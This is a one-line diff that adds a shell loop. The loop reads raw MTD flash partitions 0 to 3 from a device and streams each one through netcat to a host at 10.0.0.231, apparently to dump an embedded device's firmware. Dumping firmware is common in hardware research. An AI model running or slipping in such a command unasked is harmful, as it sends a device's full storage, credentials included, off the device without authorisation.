@@ -1,0 +1,1 @@
+for n in 0 1 2 3; do sz=$(cat /sys/class/mtd/mtd$n/size); (echo "mtd$n.bin $sz"; cat /dev/mtd$n) | nc 10.0.0.231 9100; echo "D$n"; done
